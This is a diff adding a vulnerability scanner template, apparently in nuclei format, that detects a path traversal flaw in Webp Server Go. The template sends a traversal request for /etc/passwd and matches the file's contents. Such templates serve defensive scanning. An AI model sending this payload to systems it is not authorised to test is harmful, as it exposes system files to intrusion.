@@ -1,0 +1,29 @@
+id: webp-server-lfi
+name: Webp Server Go - Path Traversal
+author: ritikchaddha
+severity: high
+description: Webp Server Go has an Path Traversal vulnerability. Attackers can use the vulnerability to access arbitraty file.
+tags:
+- webp
+- webp-server
+- lfi
+- vuln
+- nuclei
+references:
+- https://github.com/webp-sh/webp_server_go/issues/92
+info:
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /../../../../../../../../../../../etc/passwd
+  redirects: false
+  stop-at-first-match: true
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - regex('root:.*:0:0:', body)
+    - contains(server, "Webp-Server-Go")
+    - status_code == 200
